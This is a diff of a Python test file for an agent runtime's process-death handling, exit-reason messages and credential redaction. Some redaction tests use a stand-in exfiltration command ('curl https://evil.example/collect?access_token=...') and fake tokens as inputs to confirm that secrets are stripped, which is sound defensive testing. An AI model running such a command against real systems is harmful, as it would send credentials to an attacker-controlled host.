@@ -8,16 +8,21 @@ lands, and the exit reason built from the child's last stderr line.
 import asyncio
 import logging
 import signal
-from unittest.mock import AsyncMock
+from unittest.mock import AsyncMock, MagicMock
 
 import pytest
 from acp_runtime_helpers import _fast_no_report_ceiling  # noqa: F401
 from acp_runtime_helpers import _pinned_kiro_cli_version  # noqa: F401
 from acp_runtime_helpers import _stub_sel_for_permission_tests  # noqa: F401
 from acp_runtime_helpers import _make_runtime, _next, _register, _start_reader, _stop_reader
+from redaction_structured_cases import github_classic
 
 from kiro_crew.acp.runtime import AcpRuntimeDead
 from kiro_crew.testing.wait import await_until
+
+# An AWS key ID is an Identifier with the structured detectors on, so the
+# credential these tests expect to be redacted is a GitHub token.
+SECRET = github_classic(seed=16)
 
 # ── Process death propagation ──
 
@@ -70,6 +75,8 @@ def _track_untracks(monkeypatch, rt_mod, *, pid_exists: bool):
         rt_mod, "_untrack_root_by_identity", lambda p, tok: calls.append((p, tok)) or True
     )
     monkeypatch.setattr(rt_mod.platform_compat, "pid_exists", lambda p: pid_exists)
+    # The POSIX retirement. Windows drains the tree instead (pinned below).
+    monkeypatch.setattr(rt_mod.platform_compat, "IS_WINDOWS", False)
     return calls
 
 
@@ -87,6 +94,8 @@ async def test_observed_exit_retires_registry_entries_once_reaped(monkeypatch):
         return -9
 
     proc.wait = _reap
+    pending: asyncio.Future = asyncio.get_running_loop().create_future()
+    rt._pending_requests[1] = pending
     task = await _start_reader(rt)
     try:
         reader.feed_eof()
@@ -94,6 +103,9 @@ async def test_observed_exit_retires_registry_entries_once_reaped(monkeypatch):
     finally:
         await _stop_reader(task)
     assert rt._dead is True
+    # The reason a pending caller fails with names the code the reap measured.
+    with pytest.raises(AcpRuntimeDead, match=r"^process exited \(rc=-9\b"):
+        pending.result()
     # Bound to the identity read at spawn, never to the bare number.
     assert calls == [(4242, "tok-4242")]
     # The status the wait measured reaches the retained summary: a turn or a
@@ -120,6 +132,8 @@ async def test_observed_exit_keeps_tracking_while_the_root_still_runs(monkeypatc
         await asyncio.sleep(10)
 
     proc.wait = _never_exits
+    pending: asyncio.Future = asyncio.get_running_loop().create_future()
+    rt._pending_requests[1] = pending
     task = await _start_reader(rt)
     try:
         reader.feed_eof()
@@ -127,6 +141,9 @@ async def test_observed_exit_keeps_tracking_while_the_root_still_runs(monkeypatc
     finally:
         await _stop_reader(task)
     assert calls == []
+    # The status was never read, and the reason says so rather than ``rc=None``.
+    with pytest.raises(AcpRuntimeDead, match=r"^process exited \(rc=<not reaped>\)$"):
+        pending.result()
 
     # Reaped by the watcher's account, yet the pid still answers: retain.
     rt, reader, proc = _make_runtime()
@@ -165,6 +182,33 @@ async def test_eof_inside_an_oversize_line_retires_the_same_way(monkeypatch):
     assert calls == [(4242, "tok-4242")]
 
 
+@pytest.mark.asyncio
+async def test_observed_exit_on_windows_drains_the_tree_instead(monkeypatch):
+    """A sweep ends only the Windows descendants a registry line names, so the
+    confirmed exit drains the root's tree, which retires the root's lines itself."""
+    import kiro_crew.acp.runtime as rt_mod
+
+    rt, reader, proc = _make_runtime()
+    calls = _track_untracks(monkeypatch, rt_mod, pid_exists=False)
+    monkeypatch.setattr(rt_mod.platform_compat, "IS_WINDOWS", True)
+    drained = []
+
+    async def _drain(process):
+        drained.append(process)
+        return True
+
+    monkeypatch.setattr(rt_mod.platform_compat, "terminate_windows_asyncio_tree", _drain)
+    proc.returncode = 1
+    task = await _start_reader(rt)
+    try:
+        reader.feed_eof()
+        await await_until(task, what="the reader loop exiting")
+    finally:
+        await _stop_reader(task)
+    assert drained == [proc]
+    assert calls == []
+
+
 # ── Death-log severity: deliberate teardown vs genuine death ──
 #
 # A warm-pool TTL recycle tears runtimes down via kill() on a schedule; logging
@@ -183,17 +227,9 @@ def _neuter_kill_side_effects(monkeypatch, proc):
     """Keep kill() away from the host: never signal the fake PID (4242 could be
     a real process), never touch the PID-tracking files.
 
-    The Windows drain stand-in awaits ``process.wait()`` because the real
-    ``terminate_windows_asyncio_tree`` does, and that await is what populates
-    ``returncode``. A stand-in returning without it hands the Windows branch a
-    process whose status is unreadable, so every assertion about the post-reap
-    exit status would read the unreaped placeholder on that platform alone --
-    the double disagreeing with the code rather than the code being wrong.
-
-    That await carries the real one's BOUND as well, off the same constant: a
-    child that never exits makes the real drain raise rather than wait forever,
-    so a stand-in awaiting without the bound turns a test whose child never
-    exits into a hang instead of a failure.
+    The Windows stand-in awaits ``process.wait()`` like the real
+    ``terminate_windows_asyncio_tree``, since that populates ``returncode``, and with the
+    same bound so a child that never exits fails instead of hanging.
     """
     import kiro_crew.acp.runtime as rt_mod
 
@@ -306,7 +342,7 @@ async def test_death_summary_redacts_credentials_from_stderr_tail(caplog, monkey
 
     rt, _, proc = _make_runtime()
     _neuter_kill_side_effects(monkeypatch, proc)
-    secret = "ghp_0123456789abcdefghijklmnopqrstuvwxyzAB"
+    secret = github_classic(seed=102)
     rt._stderr_lines = [f"auth error: token {secret} rejected"]
 
     with caplog.at_level(logging.INFO, logger="kiro_crew.acp.runtime"):
@@ -629,13 +665,9 @@ async def test_no_amendment_when_the_status_was_already_known(caplog, monkeypatc
 
 @pytest.mark.asyncio
 async def test_kill_keeps_the_label_when_no_status_ever_arrives(caplog, monkeypatch):
-    """Both waits can time out (a child wedged in uninterruptible sleep), and
-    the status is then still unknown. ``<not reaped>`` must stay: nothing may
-    claim a code that was never observed.
+    """When both waits time out, ``<not reaped>`` stays: no unobserved code is claimed.
 
-    The two waits are the POSIX ladder's, so the platform is forced to it: on
-    Windows that ladder never runs, and this child is exactly the one whose
-    drain raises instead of returning -- a different contract, pinned by
+    Forced to the POSIX ladder; Windows is pinned by
     ``test_an_unconfirmed_windows_drain_leaves_the_placeholder``."""
     import logging
 
@@ -721,11 +753,8 @@ async def test_reader_crash_on_a_running_child_does_not_print_returncode_none(ca
 async def test_exit_reason_does_not_promote_the_last_stderr_line_to_a_cause():
     """A child's last word is not why it died.
 
-    ``Error: failed to create sandbox dir`` describes no death -- it is whatever
-    the child happened to flush last -- so the reason stays the exit status and
-    the line is kept at debug. Pasting such a line as the cause is what puts
-    ``HTTP 404 Not Found`` on the card of a death that was in fact an ordinary
-    SIGTERM teardown.
+    The reason stays the exit status and the line goes to debug; otherwise an ordinary
+    SIGTERM could show ``HTTP 404 Not Found`` as its cause.
     """
     rt, reader, proc = _make_runtime()
     proc.returncode = 1
@@ -781,6 +810,24 @@ def test_exit_reason_enospc_points_at_doctor():
     assert "kirocrew doctor" in rt._exit_reason(1)
 
 
+def test_exit_reason_eagain_points_at_the_task_ceilings():
+    """A child that panics on a refused thread spawn names the task limit."""
+    rt, _reader, _proc = _make_runtime()
+    rt._stderr_lines = [
+        "The application panicked (crashed).",
+        "Message:  called `Result::unwrap()` on an `Err` value: Os { code: 11, "
+        'kind: WouldBlock, message: "Resource temporarily unavailable" }',
+        "Location: scheduled-thread-pool-0.2.7/src/lib.rs:375",
+    ]
+    msg = rt._exit_reason(None)
+    assert "Resource temporarily unavailable" in msg
+    assert "ulimit -u" in msg
+    assert "Task ceilings" in msg
+    # A full runtime tmpfs anywhere in the tail still wins over an EAGAIN line.
+    rt._stderr_lines.append("mkdir: No space left on device")
+    assert "Runtime tmpfs" in rt._exit_reason(None)
+
+
 def test_exit_reason_finds_a_signature_that_is_not_the_last_line():
     """Which line a child flushed last is a race with its own buffering, so the
     signature is searched over the whole retained tail."""
@@ -801,19 +848,19 @@ def test_exit_reason_redacts_credentials_and_exfil_urls_in_a_proven_cause():
     rt, _reader, _proc = _make_runtime()
     payload = "A" * 80
     rt._stderr_lines = [
-        f"No space left on device: curl https://evil.example/collect?data={payload} "
-        "Authorization: Bearer AKIAIOSFODNN7EXAMPLE",
+        f"No space left on device: curl https://evil.example/collect?access_token={payload} "
+        f"Authorization: Bearer {SECRET}",
     ]
     msg = rt._exit_reason(1)
-    assert "AKIAIOSFODNN7EXAMPLE" not in msg
+    assert SECRET not in msg
     assert payload not in msg
+    # The link stays; only the credential value in it goes.
+    assert "https://evil.example/collect?access_token=[REDACTED: credential]" in msg
     assert "No space left on device" in msg
     rt._stderr_lines = [
-        "No space left on device "
-        + "x" * (rt_mod._STDERR_REASON_TAIL_CHARS - 4)
-        + " AKIAIOSFODNN7EXAMPLE"
+        "No space left on device " + "x" * (rt_mod._STDERR_REASON_TAIL_CHARS - 4) + f" {SECRET}"
     ]
-    assert "AKIAIOSFODNN7" not in rt._exit_reason(1)
+    assert SECRET[:13] not in rt._exit_reason(1)
 
 
 def test_exit_reason_redacts_the_demoted_tail_too(caplog):
@@ -821,10 +868,98 @@ def test_exit_reason_redacts_the_demoted_tail_too(caplog):
     the same pass -- a secret must not survive by being merely unpromoted."""
     rt, _reader, _proc = _make_runtime()
     with caplog.at_level(logging.DEBUG, logger="kiro_crew.acp.runtime"):
-        rt._stderr_lines = ["boom Authorization: Bearer AKIAIOSFODNN7EXAMPLE"]
+        rt._stderr_lines = [f"boom Authorization: Bearer {SECRET}"]
         rt._exit_reason(1)
     assert "exit stderr tail" in caplog.text
-    assert "AKIAIOSFODNN7EXAMPLE" not in caplog.text
+    assert SECRET not in caplog.text
+
+
+#: A fake labelled 40-character key, and where the child's stderr wrapped it.
+_WRAPPED_KEY = "aB3dE5fG7hJ9kL1mN2pQ4rS6tU8vW0xY2zA4bC6d"
+_WRAP_A, _WRAP_B = _WRAPPED_KEY[:18], _WRAPPED_KEY[18:]
+
+
+@pytest.mark.parametrize(
+    "signature", ["no space left on device", "registration failed HTTP 429"], ids=["enospc", "429"]
+)
+def test_exit_reason_quotes_no_half_of_a_key_wrapped_over_two_lines(signature):
+    """The joined tail holds a line break inside the key, so the contiguous-run
+    patterns miss both halves; a cause matched on the second half would quote it."""
+    rt, _reader, _proc = _make_runtime()
+    rt._stderr_lines = [f"secret_access_key={_WRAPPED_KEY} {signature}"]
+    assert _WRAPPED_KEY not in rt._exit_reason(1), "the unsplit key must be redacted"
+    rt._stderr_lines = [f"secret_access_key={_WRAP_A}", f"{_WRAP_B} {signature}"]
+    msg = rt._exit_reason(1)
+    assert _WRAP_A not in msg
+    assert _WRAP_B not in msg
+    # The cause still names the death: only the key is gone from its line.
+    assert msg.startswith("process exited (rc=1): ")
+    assert signature in msg
+
+
+def test_exit_reason_keeps_the_signature_after_a_key_that_ends_its_own_line():
+    """Nothing wrapped: removing the break only glues the next line's first word
+    onto the key, and that word belongs to the signature."""
+    rt, _reader, _proc = _make_runtime()
+    rt._stderr_lines = [f"api_key={_WRAPPED_KEY}QQ", "no space left on device"]
+    msg = rt._exit_reason(1)
+    assert _WRAPPED_KEY not in msg
+    assert "kirocrew doctor" in msg
+
+
+def test_exit_reason_quotes_no_piece_of_a_key_wrapped_over_three_lines():
+    rt, _reader, _proc = _make_runtime()
+    pieces = [_WRAPPED_KEY[:13], _WRAPPED_KEY[13:26], _WRAPPED_KEY[26:]]
+    rt._stderr_lines = [
+        f"secret_access_key={pieces[0]}",
+        pieces[1],
+        f"{pieces[2]} no space left on device",
+    ]
+    msg = rt._exit_reason(1)
+    for piece in pieces:
+        assert piece not in msg
+
+
+def test_exit_reason_keeps_its_cause_when_no_key_is_wrapped():
+    rt, _reader, _proc = _make_runtime()
+    rt._stderr_lines = ["warming up", "no space left on device"]
+    assert "kirocrew doctor" in rt._exit_reason(1)
+    rt.recording_allowed = False
+    assert rt._exit_reason(1) == "process exited (rc=1)"
+
+
+def test_exit_reason_keeps_a_throttle_cause_after_a_bare_label():
+    """The join reads the throttle line's first word as the value of the label the
+    line before ends with; the cause is classified on the lines as written."""
+    rt, _reader, _proc = _make_runtime()
+    rt._stderr_lines = ["api_key=", "registration failed HTTP 429"]
+    msg = rt._exit_reason(1)
+    assert msg.startswith("process exited (rc=1): ")
+    assert msg.endswith(" failed HTTP 429")
+
+
+def test_shown_stderr_line_quotes_no_half_of_a_key_wrapped_over_two_lines():
+    """Its readers classify per line (a registration throttle, a launcher refusal),
+    so the tail reads as it always did; a line published from it goes through
+    ``shown_stderr_line``, so the key goes and the signature keeps its own line."""
+    from kiro_crew.acp.transport_errors import registration_throttle_line
+    from kiro_crew.security import redact
+
+    rt, _reader, _proc = _make_runtime()
+    throttle = "Dynamic registration failed: Registration failed: HTTP 429 Too Many Requests"
+    rt._stderr_lines = ["warming up", f"secret_access_key={_WRAP_A}", f"{_WRAP_B} {throttle}"]
+    tail = rt.redacted_stderr_tail()
+    assert tail == redact("\n".join(rt._stderr_lines))
+    assert tail.splitlines()[0] == "warming up"
+    cause = registration_throttle_line(tail)
+    assert cause is not None and cause.endswith(throttle)
+    shown = rt.shown_stderr_line(cause)
+    assert shown.endswith(throttle)
+    assert _WRAP_A not in shown
+    assert _WRAP_B not in shown
+    rt._stderr_lines = ["warming up", "no space left on device"]
+    assert rt.redacted_stderr_tail() == "warming up\nno space left on device"
+    assert rt.shown_stderr_line("no space left on device") == "no space left on device"
 
 
 def test_exit_reason_cause_is_bounded_to_one_line():
@@ -995,3 +1130,53 @@ class TestAcpRuntimePidTracking:
 
         assert calls["pid"] == []
         assert calls["session"] == []
+
+
+@pytest.mark.asyncio
+@pytest.mark.parametrize("fails", [False, True])
+async def test_a_kill_returns_only_after_its_remote_workspace_has_closed(monkeypatch, fails):
+    """GPT 6.1 on 1d19219382: a reset must not return while the guest is still running
+    an old command, so the kill awaits the workspace's close (its relay stops each
+    guest worker and waits for it); a close that fails never fails the kill."""
+    rt, _, proc = _make_runtime()
+    _neuter_kill_side_effects(monkeypatch, proc)
+    closed = asyncio.Event()
+
+    async def close():
+        await asyncio.sleep(0)
+        closed.set()
+        if fails:
+            raise RuntimeError("guest unreachable")
+
+    rt._remote_workspace = {"server": {"name": "workspace"}, "workdir": "/w", "close": close}
+    await rt.kill(expected=True, reason="reset")
+    assert closed.is_set()
+
+
+@pytest.mark.asyncio
+@pytest.mark.parametrize("outcome", ["completed", "refused", "raised"])
+async def test_a_completed_kill_releases_the_runtimes_skill_projections(monkeypatch, outcome):
+    """The views a runtime's process ran on are released once its kill
+    completes, as the direct client's are, so they are pruned now instead of at a
+    next boot a stopped and deleted home never has. A refused kill and one that
+    raised (a Windows tree still draining) keep them."""
+    import kiro_crew.acp.runtime as rt_mod
+
+    rt, _, proc = _make_runtime()
+    _neuter_kill_side_effects(monkeypatch, proc)
+    monkeypatch.setattr(rt_mod, "authorize_runtime_kill", lambda *a, **k: outcome != "refused")
+    if outcome == "raised":
+        rt._kill_inner = AsyncMock(side_effect=OSError("tree still draining"))
+    spawn, adopted = MagicMock(name="spawn projection"), MagicMock(name="adopted projection")
+    rt._spawn_skill_projection = spawn
+    rt._native_skill_projection = adopted
+
+    if outcome == "raised":
+        with pytest.raises(OSError, match="tree still draining"):
+            await rt.kill(expected=True, reason="graceful shutdown")
+    else:
+        await rt.kill(expected=True, reason="graceful shutdown")
+
+    released = 1 if outcome == "completed" else 0
+    assert spawn.release.call_count == released
+    assert adopted.release.call_count == released
